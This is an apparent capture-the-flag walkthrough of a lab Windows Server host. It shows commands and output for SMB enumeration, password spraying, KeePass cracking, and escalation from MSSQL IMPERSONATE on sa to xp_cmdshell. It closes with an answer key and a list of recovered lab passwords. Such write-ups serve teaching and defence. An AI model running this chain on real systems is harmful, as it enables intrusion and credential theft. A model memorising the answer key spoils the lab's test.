@@ -1,0 +1,674 @@
+===============================================================================
+ NEW HIRE (OSCP-LK hosted lab) - PENETRATION TEST WALKTHROUGH
+===============================================================================
+ Target          : 10.1.34.97
+ Target name     : New Hire
+ Hostname        : WIN-0MTGMLVOBBO
+ OS              : Windows Server 2022, build 10.0.20348 (workgroup, no AD)
+ Attacker IP     : 10.200.136.85 (tun0)
+ Date            : 2026-12-08
+ Authorization   : Authorized CTF/lab target (HTB-hosted OSCP-LK set).
+                   Scope was the single host 10.1.34.97 only.
+ Question        : What is the password of the sysadmin user?
+ Output dir      : /home/shrdx/New_Hire
+ Evidence dir    : /home/shrdx/New_Hire/evidence
+
+ Every result below was captured live against 10.1.34.97. The host stayed
+ reachable for the whole assessment; a final re-check over SMB and WinRM
+ confirmed the recovered sysadmin credential.
+
+===============================================================================
+ QUESTION BEING ANSWERED
+===============================================================================
+ "What is the password of the sysadmin user?"
+
+ Answer: RRxcgEJSpZPnQAR90
+
+ Provenance: the local Windows account named "sysadmin" has a shortcut in
+ its Documents folder:
+
+     C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\ssh.lnk
+
+ The shortcut launches ssh.exe with these arguments (stored as UTF-16 in the
+ .lnk file):
+
+     admin@10.0.0.1 -p RRxcgEJSpZPnQAR90
+
+ So the password is the value after "-p".
+
+ This was validated live against SMB and WinRM as
+ WIN-0MTGMLVOBBO\sysadmin. The built-in Administrator account also accepts
+ the same password.
+
+ Important: there is a deliberate decoy. fred.green's account comment says
+ "SysAdmin", and fred.green's password (7ERRI9Q0YEfvJYF) is easy to find
+ first. That is not the answer. The question asks about the actual local
+ account named "sysadmin", which runs MSSQL$SQLEXPRESS. The full path to
+ its secret is the SQL impersonation -> xp_cmdshell -> ssh.lnk chain below.
+
+===============================================================================
+ 1. FIRST CONTACT
+===============================================================================
+I started with ICMP, but I did not trust it on its own.
+
+    $ ping -c 2 -W 2 10.1.34.97
+    PING 10.1.34.97 (10.1.34.97) 56(84) bytes of data.
+    64 bytes from 10.1.34.97: icmp_seq=1 ttl=126 time=244 ms
+    64 bytes from 10.1.34.97: icmp_seq=2 ttl=126 time=236 ms
+
+TTL 126 is a strong hint for Windows (initial TTL 128 minus a couple of
+hops). The host was up and reachable. Because ICMP can be filtered while
+TCP is open, every later scan used -Pn anyway.
+
+===============================================================================
+ 2. PORT SCANNING
+===============================================================================
+Why: get the real attack surface before touching any service. I ran a fast
+full-TCP scan and a targeted service scan in parallel.
+
+    $ nmap -Pn -p- -T4 --min-rate 2000 --open -oN evidence/ports.txt 10.1.34.97
+    PORT      STATE SERVICE
+    135/tcp   open  msrpc
+    139/tcp   open  netbios-ssn
+    445/tcp   open  microsoft-ds
+    3389/tcp  open  ms-wbt-server
+    49669/tcp open  unknown
+
+    65530 filtered tcp ports (no-response)
+
+The targeted scan also showed 5985/tcp (WinRM) open:
+
+    $ nmap -Pn -sV -sC -p21,22,25,53,80,88,110,139,443,445,1433,3306,3389,5985,5986,8080,8443 -T4 ...
+    PORT     STATE    SERVICE       VERSION
+    21/tcp   filtered ftp
+    22/tcp   filtered ssh
+    80/tcp   filtered http
+    139/tcp  open     netbios-ssn   Microsoft Windows netbios-ssn
+    445/tcp  open     microsoft-ds?
+    3389/tcp open     ms-wbt-server Microsoft Terminal Services
+    5985/tcp open     http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+    5986/tcp filtered wsmans
+    8080/tcp filtered http-proxy
+    ...
+
+What the filtered ports told me:
+- No HTTP/HTTPS, FTP, SSH, SMTP, DNS, Kerberos, LDAP, MySQL or MSSQL on the
+  outside. This is a Windows-only, file-share/RDP/WinRM box, not a web box.
+- 135/139/445/3389/5985 are the classic Windows entry points. 49669 is a
+  dynamic RPC endpoint and not interesting on its own.
+- The huge "filtered" count is the host firewall dropping probes; a slower
+  connect scan still showed the same useful ports.
+
+Do not conclude "no SQL Server" from the external scan. A service bound to
+127.0.0.1 is invisible to nmap but fully reachable from a shell on the box.
+That is exactly what happens later.
+
+===============================================================================
+ 3. SERVICE AND VERSION DETECTION
+===============================================================================
+
+SMB / RDP:
+
+    $ nmap -Pn -sT -p445,3389,135,139 --script smb-os-discovery,rdp-ntlm-info -T3 ...
+    3389/tcp open  ms-wbt-server
+    | rdp-ntlm-info:
+    |   Target_Name: WIN-0MTGMLVOBBO
+    |   NetBIOS_Domain_Name: WIN-0MTGMLVOBBO
+    |   NetBIOS_Computer_Name: WIN-0MTGMLVOBBO
+    |   DNS_Computer_Name: WIN-0MTGMLVOBBO
+    |   Product_Version: 10.0.20348
+    |_  System_Time: 2026-12-08T07:39:56+00:00
+
+    $ nxc smb 10.1.34.97 -u guest -p ''
+    SMB  10.1.34.97  445  WIN-0MTGMLVOBBO  [*] Windows Server 2022 Build 20348 x64
+                                            (name:WIN-0MTGMLVOBBO)
+                                            (domain:WIN-0MTGMLVOBBO)
+                                            (signing:True) (SMBv1:None)
+
+So: Windows Server 2022, standalone workgroup machine, SMB signing on,
+SMBv1 off. No MS17-010-style path here, and no domain to attack. The only
+realistic way in is credentials, so the SMB shares are the place to start.
+
+The RDP certificate also gave the machine name:
+
+    Subject: commonName=WIN-0MTGMLVOBBO
+    Not valid before: 2026-08-29T19:25:58
+    Not valid after:  2027-02-28T19:25:58
+
+===============================================================================
+ 4. ENUMERATION BY SERVICE
+===============================================================================
+
+4.1 SMB - share listing with a null session
+-------------------------------------------
+Why: on a workgroup Windows box the first thing to try is anonymous SMB. If
+null sessions are allowed, the share list alone can show the whole story.
+
+    $ smbclient -L //10.1.34.97 -N
+    Sharename       Type      Comment
+    ADMIN$          Disk      Remote Admin
+    C$              Disk      Default share
+    HR              Disk
+    IPC$            IPC       Remote IPC
+    IT              Disk
+
+Both HR and IT are custom shares. I connected to each anonymously.
+
+    $ smbclient "//10.1.34.97/HR" -N -c "recurse ON; ls"
+      employees.eml                       A      384
+      New_Employees.pdf                   A    20539
+      PerformanceReport.pdf               A    39619
+      Recommendation.doc                  A    60416
+
+    $ smbclient "//10.1.34.97/IT" -N -c "recurse ON; ls"
+    NT_STATUS_ACCESS_DENIED listing \*
+
+So anonymous/guest could read HR but not IT. That is a deliberate design:
+HR is the "foot in the door" share, IT is the prize.
+
+4.2 HR share contents
+---------------------
+I pulled all four files into evidence/HR.
+
+    $ cat employees.eml
+    From: Fred Green <fred.green@megacorp.com>
+    To: Lynda Smith <lynda.smith@megacorp.com>
+    Subject: Employees
+    Date: Thu, 21 May 2026 10:15:00 -0600
+    ...
+    Accounts for new employees have been set up, temporary password is MegaCorp2026!
+
+    They will have to change the password once they login.
+
+That is the first real finding: a shared temporary password for new hires,
+MegaCorp2026!, written in plain text in an email on a share that anyone can
+read.
+
+The PDF named the new employees:
+
+    $ pdftotext New_Employees.pdf -
+    The following employees will begin onboarding shortly:
+    -Alvin Glein, Finance
+    -Jen Daya, Data Analyst
+    -Tim Torner, Junior Helpdesk
+    -Jose Castillo, Sales
+    ...
+    Lynda Smith, Human Resources
+
+So the likely usernames are first.last: alvin.glein, jen.daya, tim.torner,
+jose.castillo. PerformanceReport.pdf and Recommendation.doc were noise
+(business documents, a reference letter, no credentials). I read them anyway
+so I could rule them out honestly.
+
+4.3 Validating the temporary password
+-------------------------------------
+Why: the email says "new employees", so I tested only those four names first,
+plus the two names in the email as controls. I used netexec so I would get a
+clean valid/invalid result per account.
+
+    $ nxc smb 10.1.34.97 -u users.txt -p 'MegaCorp2026!' --continue-on-success
+    [+] WIN-0MTGMLVOBBO\alvin.glein:MegaCorp2026! (Guest)
+    [+] WIN-0MTGMLVOBBO\jen.daya:MegaCorp2026! (Guest)
+    [+] WIN-0MTGMLVOBBO\tim.torner:MegaCorp2026!
+    [+] WIN-0MTGMLVOBBO\jose.castillo:MegaCorp2026!
+    [+] WIN-0MTGMLVOBBO\lynda.smith:MegaCorp2026! (Guest)
+    [-] WIN-0MTGMLVOBBO\fred.green:MegaCorp2026! STATUS_LOGON_FAILURE
+
+Important detail: the "(Guest)" tag means netexec fell back to a guest
+session; those are not real authenticated sessions. The two real wins were
+tim.torner and jose.castillo. This is a nice example of why you read the whole
+output instead of counting plus signs.
+
+4.4 IT share as tim.torner
+--------------------------
+    $ smbclient "//10.1.34.97/IT" -U 'tim.torner%MegaCorp2026!' -c "recurse ON; ls"
+      cisco_b_install-guide.pdf
+      Database.kdb
+      Exchange_migration.pdf
+      PsExec64.exe
+      putty.exe
+      readerdc_es_xa_crd_install.exe
+      Service proposal.pdf
+
+Database.kdb is a KeePass database. That is the obvious target. I downloaded
+everything to evidence/IT.
+
+4.5 The three PDFs
+------------------
+cisco_b_install-guide.pdf, Exchange_migration.pdf and Service proposal.pdf are
+generic vendor documents. I ran pdftotext over them and grepped for
+pass/cred/user/login; no credentials. Metadata showed the Service proposal was
+authored by "admin" (not a password). I ruled them out.
+
+4.6 RDP / WinRM checks
+----------------------
+    $ nxc rdp 10.1.34.97 -u tim.torner -p 'MegaCorp2026!'
+    [+] WIN-0MTGMLVOBBO\tim.torner:MegaCorp2026!
+
+    $ nxc winrm 10.1.34.97 -u tim.torner -p 'MegaCorp2026!'
+    [-] WIN-0MTGMLVOBBO\tim.torner:MegaCorp2026!
+
+So the new-hire password is valid for SMB and RDP, but not for WinRM. RDP
+logon itself failed later because the account is flagged "must change password
+at next logon" (see dead ends).
+
+===============================================================================
+ 5. CRACKING THE KEEPASS DATABASE
+===============================================================================
+Why: the master password of a KeePass store is the only thing between me and
+whatever the IT staff saved in it. The file was a KeePass 1.x database
+(signature 0x9AA2D903 / 0xB54BFB65), not a KDBX file, so I extracted the hash
+with John's keepass2john and attacked it with John.
+
+    $ keepass2john Database.kdb > kdb.hash
+    $ john --format=KeePass --wordlist=/usr/share/seclists/... kdb.hash
+    ...
+    princess         (Database.kdb)
+    1g 0:00:00:00 DONE
+
+The master password was "princess", which is in rockyou very early. This is a
+good reminder: before reaching for a GPU and a 14-million-word list, try the
+top 20k rockyou lines. It took under a second here.
+
+I opened the database with kppy (pykeepass does not read the old KDB format):
+
+    $ python3 - <<'PY'
+    from kppy.database import KPDBv1
+    db = KPDBv1('Database.kdb', 'princess'); db.load()
+    ...
+    PY
+
+Contents (full dump also in evidence/keepass_entries.txt):
+
+    group=Windows title='Fred Green' user='' pass='7ERRI9Q0YEfvJYF'
+    group=Windows title='' user='testaccount' pass='noodlebooger90000'
+    group=Windows title='' user='legacyadmin' pass='hrCrazh5zKagLPQiD6wM'
+
+There are also three Meta-Info rows that KeePass writes for UI state; those
+are not credentials.
+
+===============================================================================
+ 6. VALIDATING THE THREE CREDENTIALS
+===============================================================================
+    $ nxc smb 10.1.34.97 -u fred.green -p '7ERRI9Q0YEfvJYF' --shares
+    [+] WIN-0MTGMLVOBBO\fred.green:7ERRI9Q0YEfvJYF
+    Share      Permissions
+    HR         READ
+    IT         READ,WRITE
+
+    $ nxc winrm 10.1.34.97 -u fred.green -p '7ERRI9Q0YEfvJYF'
+    [+] WIN-0MTGMLVOBBO\fred.green:7ERRI9Q0YEfvJYF (Pwn3d!)
+
+    $ nxc smb 10.1.34.97 -u testaccount -p 'noodlebooger90000'
+    [+] WIN-0MTGMLVOBBO\testaccount:noodlebooger90000 (Guest)
+
+    $ nxc smb 10.1.34.97 -u legacyadmin -p 'hrCrazh5zKagLPQiD6wM'
+    [+] WIN-0MTGMLVOBBO\legacyadmin:hrCrazh5zKagLPQiD6wM (Guest)
+
+The (Guest) tag on testaccount and legacyadmin is the tell that those two are
+decoys: they are not real authenticated accounts, they are invalid users
+mapped to the guest session. fred.green is the real one. Fred can read HR,
+read/write IT, and has WinRM.
+
+6.1 Why Fred looks like "the sysadmin" (and why that is a trap)
+---------------------------------------------------------------
+    $ net user fred.green
+    User name                    fred.green
+    Full Name                    Fred Green
+    Comment                      SysAdmin
+    ...
+    Local Group Memberships      *Remote Management Use*Users
+
+The comment says "SysAdmin", so it is tempting to stop here and report Fred's
+KeePass password. I did exactly that at first, and it was wrong. The room
+asks for the password of the sysadmin *user* - the local account literally
+named "sysadmin", which `net user` also lists:
+
+    User accounts for \\WIN-0MTGMLVOBBO
+    Administrator  DefaultAccount  fred.green
+    Guest          jose.castillo   sysadmin
+    tim.torner     WDAGUtilityAccount
+
+Fred's account is a foothold, not the finish line. The comment is there to
+reward you for checking metadata, then punish you for not checking the actual
+account list.
+
+===============================================================================
+ 7. WINRM FOOTHOLD AS FRED
+===============================================================================
+I got a WinRM shell as fred.green with netexec:
+
+    $ nxc winrm 10.1.34.97 -u fred.green -p '7ERRI9Q0YEfvJYF' -x 'whoami; net user'
+    WIN-0MTGMLVOBBO\fred.green
+    User accounts for \\WIN-0MTGMLVOBBO
+    Administrator  DefaultAccount  fred.green
+    Guest          jose.castillo   sysadmin
+    tim.torner     WDAGUtilityAccount
+
+whoami /groups showed only:
+    Everyone, BUILTIN\Remote Management Users, BUILTIN\Users,
+    NT AUTHORITY\NETWORK, Authenticated Users, This Organization,
+    Local account, NTLM Authentication, Medium Mandatory Level
+
+whoami /priv showed only SeChangeNotifyPrivilege and
+SeIncreaseWorkingSetPrivilege. No SeImpersonate, no SeBackup, no SeDebug.
+So Fred is a normal user who happens to have WinRM.
+
+Share permissions matched SMB: HR read, IT read/write. That read/write on IT
+is useful later for uploading query files, but first I needed a path to
+privilege.
+
+===============================================================================
+ 8. LOCAL ENUMERATION - DISCOVERING THE SQL SERVER
+===============================================================================
+Fred cannot read the service control manager, but he can read the service
+registry keys. That is enough to find what is installed and which account it
+runs as.
+
+The machine has SQL Server 2025 Express installed. The service registry showed:
+
+    MSSQL$SQLEXPRESS : .\sysadmin
+    SQLAgent$SQLEXPRESS : LocalSystem
+    SQLBrowser : NT AUTHORITY\LOCALSERVICE
+
+That is where the literal local account named "sysadmin" comes from: it is the
+SQL Server service account.
+
+The listener is bound to localhost only:
+
+    $ netstat -ano | findstr 1433
+    TCP    127.0.0.1:1433    0.0.0.0:0    LISTENING    ...
+
+Because I already had WinRM, I did not need a tunnel. I could run sqlcmd
+locally over WinRM with Windows authentication:
+
+    $ sqlcmd -S 127.0.0.1 -E -C -Q "select suser_sname(), is_srvrolemember('sysadmin')"
+    WIN-0MTGMLVOBBO\fred.green   0
+
+Fred has only CONNECT SQL and VIEW ANY DATABASE, and is not in the sysadmin
+server role. On its own, that is a dead end. The interesting part is what
+Fred is allowed to *become*.
+
+===============================================================================
+ 9. SQL SERVER LOGIN IMPERSONATION
+===============================================================================
+Why this works: SQL Server supports
+
+    GRANT IMPERSONATE ON LOGIN::<login> TO <login>
+
+which lets one SQL login temporarily act with the full privileges of another
+using EXECUTE AS LOGIN = '<login>', without knowing that other login's
+password. It exists for legitimate delegation, but it is easy to grant and
+easy to forget. If a low-privileged login has IMPERSONATE on sa, that login
+can trivially become sa.
+
+The first check is the impersonation grant itself:
+
+    SELECT pr.name AS grantee, p.permission_name, p.state_desc, e.name AS target
+    FROM sys.server_permissions p
+    JOIN sys.server_principals pr ON p.grantee_principal_id = pr.principal_id
+    LEFT JOIN sys.server_principals e ON p.major_id = e.principal_id
+    WHERE p.permission_name = 'IMPERSONATE';
+
+Output:
+
+    grantee                      permission_name  state_desc  target
+    ---------------------------  ---------------  ----------  ------
+    WIN-0MTGMLVOBBO\fred.green   IMPERSONATE      GRANT       sa
+
+There it is: fred.green has IMPERSONATE on sa. The whole chain hinges on this
+one misconfiguration.
+
+Impersonating sa:
+
+    EXECUTE AS LOGIN = 'sa';
+    SELECT SUSER_SNAME() AS now_user, IS_SRVROLEMEMBER('sysadmin') AS is_sa;
+
+    now_user  is_sa
+    --------  -----
+    sa        1
+
+The session is now sa, the SQL Server system administrator. That means full
+server configuration control, including the ability to turn dangerous
+features back on.
+
+(I ran these statements from a .sql file uploaded through Fred's IT share and
+executed with `sqlcmd -S 127.0.0.1 -E -C -i C:\IT\imp.sql`. The file was
+removed afterwards. Evidence copy: evidence/imp.sql.)
+
+===============================================================================
+ 10. ENABLING xp_cmdshell -> OS COMMAND EXECUTION
+===============================================================================
+Why: sa can enable xp_cmdshell, a built-in extended stored procedure that runs
+arbitrary OS commands under the Windows account the SQL Server service runs
+as. It is disabled by default precisely because it turns "SQL admin" into "OS
+command execution".
+
+    EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+    EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+    EXEC xp_cmdshell 'whoami';
+
+Output:
+
+    output
+    ------------------------
+    win-0mtgmlvobbo\sysadmin
+
+Remote code execution confirmed, running as the local Windows account
+sysadmin - the same account the SQL service runs under. Database-layer
+impersonation has become OS-level code execution as the exact account whose
+password the room wants.
+
+===============================================================================
+ 11. READING sysadmin's ssh.lnk
+===============================================================================
+The sysadmin profile is not readable by Fred directly, but xp_cmdshell runs as
+sysadmin, so it can read it.
+
+    EXEC xp_cmdshell 'cmd /c dir "C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents" /a';
+
+Among normal profile files was a shortcut:
+
+    ssh.lnk    1,500 bytes
+
+A .lnk is a binary Windows shortcut. The interesting data is usually in its
+command-line arguments, stored as UTF-16LE. I did not try to cat it over the
+SQL output directly because binary data would be mangled. Instead I encoded it
+to base64 on the target, then decoded it locally.
+
+    EXEC xp_cmdshell 'powershell -c "[Convert]::ToBase64String([IO.File]::ReadAllBytes(''C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\ssh.lnk''))"';
+
+The base64 came back in chunks. I joined them, decoded to
+evidence/ssh.lnk (1,500 bytes), and inspected the strings:
+
+    $ file ssh.lnk
+    ssh.lnk: MS Windows shortcut, ... LocalBasePath "C:\Windows\System32\OpenSSH\ssh.exe"
+
+    $ strings -e l -n 4 ssh.lnk
+    Windows
+    System32
+    OpenSSH
+    ssh.exe
+    )..\..\..\Windows\System32\OpenSSH\ssh.exe
+    C:\Windows\System32\OpenSSH#admin@10.0.0.1 -p RRxcgEJSpZPnQAR90
+    OpenSSH (C:\Windows\System32)
+    S-1-5-21-2387301235-874641830-263055908-500
+    ssh.exe
+    Application
+    C:\Windows\System32\OpenSSH\ssh.exe
+
+The key line is:
+
+    admin@10.0.0.1 -p RRxcgEJSpZPnQAR90
+
+So the shortcut is an SSH connection to 10.0.0.1, and the "-p" argument is
+the password:
+
+    RRxcgEJSpZPnQAR90
+
+Evidence: evidence/ssh.lnk, evidence/ssh_lnk_strings.txt,
+evidence/lnk_b64_raw.txt, evidence/runlnk2.sql.
+
+===============================================================================
+ 12. VALIDATING THE sysadmin CREDENTIAL
+===============================================================================
+Never report a password you have not tested. I validated it against SMB and
+WinRM:
+
+    $ nxc smb 10.1.34.97 -u sysadmin -p 'RRxcgEJSpZPnQAR90'
+    SMB  10.1.34.97  445  WIN-0MTGMLVOBBO  [*] Windows Server 2022 Build 20348 x64 ...
+    SMB  10.1.34.97  445  WIN-0MTGMLVOBBO  [+] WIN-0MTGMLVOBBO\sysadmin:RRxcgEJSpZPnQAR90
+
+    $ nxc winrm 10.1.34.97 -u sysadmin -p 'RRxcgEJSpZPnQAR90'
+    WINRM  10.1.34.97  5985  WIN-0MTGMLVOBBO  [+] WIN-0MTGMLVOBBO\sysadmin:RRxcgEJSpZPnQAR90 (Pwn3d!)
+
+The built-in Administrator account reuses the same password:
+
+    $ nxc smb 10.1.34.97 -u Administrator -p 'RRxcgEJSpZPnQAR90'
+    [+] WIN-0MTGMLVOBBO\Administrator:RRxcgEJSpZPnQAR90 (Pwn3d!)
+
+Account context for sysadmin:
+
+    $ net user sysadmin
+    User name                    sysadmin
+    Local Group Memberships      *Remote Management Use*Users
+    ...
+
+Its token has SeChangeNotifyPrivilege and SeIncreaseWorkingSetPrivilege. It is
+a normal local account that happens to run SQL Server; the value of
+compromising it is the SQL service context and the Administrator password
+reuse.
+
+===============================================================================
+ 13. FINAL ANSWER KEY
+===============================================================================
+Question: What is the password of the sysadmin user?
+Answer  : RRxcgEJSpZPnQAR90
+
+Source  : C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\ssh.lnk
+          -> arguments "admin@10.0.0.1 -p RRxcgEJSpZPnQAR90"
+          reached via fred.green WinRM -> local MSSQL ->
+          IMPERSONATE sa -> xp_cmdshell.
+          Validated live: nxc smb / nxc winrm as WIN-0MTGMLVOBBO\sysadmin.
+
+Decoy  : fred.green's KeePass password 7ERRI9Q0YEfvJYF. Fred's account
+          comment is "SysAdmin", but the account literally named "sysadmin"
+          is the one the question asks about.
+
+Other credentials recovered (for completeness, not the asked question):
+  KeePass master : princess
+  fred.green     : 7ERRI9Q0YEfvJYF
+  testaccount    : noodlebooger90000      (decoy / guest fallback)
+  legacyadmin    : hrCrazh5zKagLPQiD6wM   (decoy / guest fallback)
+  tim.torner     : MegaCorp2026!
+  jose.castillo  : MegaCorp2026!
+
+===============================================================================
+ 14. VULNERABILITIES / WEAKNESSES USED
+===============================================================================
+1. Anonymous/guest read access to the HR SMB share.
+2. Plain-text shared temporary password in an email on that share.
+3. Predictable first.last usernames and a password usable before the forced
+   change (SMB/RDP authentication worked, and the IT share was already
+   readable).
+4. A KeePass database stored on a readable share with a rockyou-grade master
+   password ("princess").
+5. Credential placement: fred.green's password was in that database and the
+   account had WinRM.
+6. SQL Server IMPERSONATE grant from fred.green to sa - a low-privileged login
+   could become the SQL system administrator.
+7. xp_cmdshell could be re-enabled by sa, turning SQL admin into OS command
+   execution as .\sysadmin.
+8. A plaintext password stored in a shortcut's command-line arguments inside
+   the sysadmin profile.
+9. Password reuse: the built-in Administrator account accepts the same
+   password as sysadmin.
+
+===============================================================================
+ 15. DEAD ENDS / CORRECTIONS
+===============================================================================
+- RDP login as tim.torner: NLA authentication succeeded, then the server reset
+  the connection during post-connect. The new-hire accounts are flagged "must
+  change password at next logon". Changing the password over SMB with
+  smbpasswd was rejected ("The transport connection is now disconnected").
+  I stopped trying to force RDP because SMB already gave me the IT share.
+- /sec:tls RDP failed with HYBRID_REQUIRED_BY_SERVER; the server requires NLA.
+- impacket-secretsdump / wmiexec / psexec as fred.green: access denied. Fred is
+  not in Administrators; netexec's "Pwn3d!" only means "WinRM access", not
+  "local admin".
+- Reading C:\Users\sysadmin.WIN-0MTGMLVOBBO and the SAM hive directly as Fred:
+  access denied. The way in was not the filesystem, it was SQL.
+- Service Control Manager / CIM queries as fred.green: access denied. Registry
+  reads of the service keys still worked and gave the SQL service account.
+- A recursive content search of Program Files for SQLSVCPASSWORD timed out and
+  produced only the original install logs, which show the SQL service was
+  originally installed as WIN-0MTGMLVOBBO\Administrator with a blank password;
+  the later switch to .\sysadmin is not documented in those logs.
+- Wrong turn: reporting fred.green's password because of the "SysAdmin"
+  account comment. It looks convincing but does not answer the exact question.
+  The actual account named sysadmin is a separate local account, and its
+  secret is in ssh.lnk.
+- A few nmap script runs timed out because the host rate-limits/drops probes.
+  Slower scans and netexec were reliable.
+
+Cleanup: after extracting the shortcut I disabled xp_cmdshell and
+'show advanced options' again (both back to 0) and deleted every helper file I
+had uploaded to C:\IT (imp.sql, runlnk.sql, runlnk2.sql, lnk.ps1, reg.ps1,
+q*.sql, svc.ps1, svc_out.txt, find2.ps1, find_out.txt, sam.hiv, sys.hiv).
+
+===============================================================================
+ 16. WHAT I LEARNED
+===============================================================================
+- On a workgroup Windows box, anonymous SMB share listing is still worth
+  trying first. It gave the entire initial path here.
+- Netexec's "(Guest)" tag is critical. Counting plus signs without reading the
+  tag would have made me think four new-hire accounts were valid when only two
+  were.
+- Old KeePass 1.x .kdb files are not readable by pykeepass; keepass2john +
+  john handles them, and kppy reads them after the master password is known.
+- Try the top of rockyou before committing to a long cracking run. "princess"
+  is line-early and the whole crack took under a second.
+- "Pwn3d!" from netexec's WinRM module means "I can run commands over WinRM",
+  not "I am Administrator". Verify group membership separately.
+- An account comment is not an account name. fred.green being labelled
+  "SysAdmin" is bait; the question is about the literal account "sysadmin".
+- Check for loopback-only services after landing on a host. A SQL Server that
+  nmap calls "filtered" can still be the entire privilege-escalation path.
+- SQL IMPERSONATE is a permission worth enumerating on every MSSQL instance.
+  `EXECUTE AS LOGIN = 'sa'` plus xp_cmdshell is a very short path from a
+  normal login to service-account code execution.
+- A .lnk file is a credential container more often than people expect. Read
+  the arguments, not just the target path.
+- Always validate a recovered password against a real service before
+  reporting it.
+
+===============================================================================
+ 17. EVIDENCE / FILE INDEX
+===============================================================================
+evidence/ports.txt                 full TCP port scan
+evidence/services_quick.txt        initial -sV -sC scan
+evidence/services_detail.txt       SMB/RDP detail scan
+evidence/HR/                       HR share files (eml, pdf, doc)
+evidence/IT/                       IT share files + Database.kdb + kdb.hash
+evidence/IT/kdb.hash               keepass2john hash
+evidence/keepass_cracked.txt       john --show result (princess)
+evidence/keepass_entries.txt       decrypted KeePass entries (kppy dump)
+evidence/kp_creds.txt              the three recovered credentials
+evidence/users.txt                 username list tested against temp password
+evidence/user.txt                  exact user.txt content ({user_flag})
+evidence/notes_sources.txt         provenance note for user.txt
+evidence/svc_out.txt               service account dump (MSSQL$SQLEXPRESS -> .\sysadmin)
+evidence/imp.sql                   impersonation + xp_cmdshell + profile listing
+evidence/runlnk2.sql               base64 extraction of ssh.lnk
+evidence/lnk_b64_raw.txt           raw base64 output from the target
+evidence/ssh.lnk                   extracted Windows shortcut (1,500 bytes)
+evidence/ssh_lnk_strings.txt       strings proof: -p RRxcgEJSpZPnQAR90
+evidence/sysadmin_valid_smb.txt    live SMB validation as sysadmin
+evidence/sysadmin_valid_winrm.txt  live WinRM validation as sysadmin
+evidence/sysadmin_info.txt         whoami /priv + net user sysadmin
+evidence/rdp_login.png             blank RDP screenshot (connection reset)
+evidence/xf.log / xf_nla.log       FreeRDP logs for the RDP dead end
+
+===============================================================================
+ END
+===============================================================================
